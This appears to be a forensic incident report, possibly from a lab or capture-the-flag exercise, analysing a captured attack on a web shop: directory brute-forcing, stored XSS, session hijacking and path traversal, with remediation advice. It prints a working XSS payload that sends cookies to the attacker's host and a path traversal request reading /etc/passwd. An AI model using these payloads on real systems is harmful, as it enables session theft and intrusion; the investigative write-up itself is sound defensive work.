@@ -1,0 +1,45 @@
+Incident Investigation Report: RetailBreach
+
+1. Executive Summary
+
+This report documents the forensic analysis of network traffic captured in RetailBreach.pcap from the ShopSphere web application environment. The investigation identified a complete attack chain consisting of reconnaissance via directory brute-forcing, a Stored Cross-Site Scripting (XSS) attack used to hijack an administrator session, and subsequent exploitation of a Local File Inclusion (LFI) / Path Traversal vulnerability to access sensitive system files. The attacker successfully compromised the admin session and read /etc/passwd from the target server.
+
+2. Key Findings
+
+1. Attacker's IP Address: The attacker operated from IP address 111.224.180.128, targeting the ShopSphere web server at 73.124.17.52.
+2. Directory Brute-Forcing Tool: The tool used for directory enumeration was Gobuster, confirmed by the User-Agent: gobuster/3.6 header present in the HTTP requests sent from the attacker's IP.
+3. XSS Payload: The attacker injected the following payload into the review submission form:
+   <script>fetch('http://111.224.180.128/'+ document.cookie);</script>
+   This was sent as a URL-encoded value in the review parameter of a POST request to /reviews.php.
+4. Admin Visit Timestamp: The administrator's browser first visited the page containing the injected malicious script on 2024-03-29 at approximately 12:09:50 UTC.
+5. Stolen Session Token: The exfiltrated administrator session token was lqkctf24s9h9lg67teu8uevn3q.
+6. Exploited Script: The vulnerable script exploited by the attacker was log_viewer.php, located in the /admin/ directory.
+7. Sensitive File Access Payload: The attacker used the path traversal payload ../../../../../../etc/passwd via the file GET parameter to access the sensitive system file.
+
+3. Attack Timeline and Technical Analysis
+
+Phase 1: Reconnaissance
+
+The attacker at 111.224.180.128 began by using Gobuster to enumerate hidden directories and files on shopsphare.com (server 73.124.17.52). The brute-forcing traffic included requests for sensitive paths such as /.git/HEAD, /.config, /.cvs, /.htaccess, and /.env. This activity revealed the administrative interface, including /admin/dashboard.php and /admin/log_viewer.php.
+
+Phase 2: Stored XSS Injection
+
+After discovering the review functionality, the attacker sent a POST request to /reviews.php containing a malicious JavaScript payload in the review parameter. The URL-encoded payload decoded to a script that sends the victim's document.cookie to the attacker's IP address (111.224.180.128) via a fetch request.
+
+Phase 3: Session Hijacking
+
+The administrator, operating from IP 135.143.142.5, visited the compromised /reviews.php page at approximately 12:09:50 UTC on March 29, 2024. The stored XSS payload executed in the administrator's browser and exfiltrated the PHPSESSID cookie value lqkctf24s9h9lg67teu8uevn3q to the attacker's server.
+
+Phase 4: Authenticated Path Traversal
+
+Using the stolen session token, the attacker authenticated to the administrative panel and accessed /admin/log_viewer.php. The attacker exploited a path traversal vulnerability through the file parameter by sending the request:
+GET /admin/log_viewer.php?file=../../../../../../etc/passwd HTTP/1.1
+The server responded with HTTP 200 OK, returning the contents of the /etc/passwd file.
+
+4. Indicators of Compromise
+
+The attacker IP address was 111.224.180.128, the victim administrator IP was 135.143.142.5, and the web server IP was 73.124.17.52. The compromised session token was lqkctf24s9h9lg67teu8uevn3q. The malicious tool User-Agent string observed was gobuster/3.6. The compromised endpoints included POST /reviews.php for XSS injection and GET /admin/log_viewer.php with the file parameter for path traversal.
+
+5. Recommendations
+
+The application should implement strict input sanitization and output encoding on all user-supplied fields, particularly the review submission form, to prevent XSS. A Content Security Policy should be deployed to restrict script execution sources. Session cookies should be configured with the HttpOnly and Secure flags to prevent client-side JavaScript access. The log_viewer.php script must validate and whitelist file paths rather than accepting arbitrary user input. Administrative endpoints should be protected with additional access controls such as IP whitelisting or multi-factor authentication. Rate limiting and a Web Application Firewall should be deployed to detect and block brute-forcing tools like Gobuster, as well as XSS and path traversal attack patterns.
